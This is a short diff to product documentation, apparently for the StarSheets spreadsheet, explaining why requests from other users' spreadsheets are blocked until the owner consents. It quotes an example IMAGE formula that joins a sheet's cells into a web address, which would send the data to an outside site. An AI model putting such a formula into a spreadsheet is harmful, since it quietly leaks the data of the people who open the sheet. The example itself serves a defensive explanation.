@@ -37,7 +37,7 @@ say-so.
 
 A formula can build a web address out of a sheet's data, for example
 `=IMAGE("https://example.com/?"&TEXTJOIN(",",1,A1:Z99))`. Loading that picture would send the
-data to that site. So, as in Excel and Google Sheets, StarSheets blocks such requests in any
+data to that site. So StarSheets blocks such requests in any
 spreadsheet that isn't yours until you agree:
 
 - **Your own spreadsheets** (ones you made in Starbase, in your own folder, last changed by you)
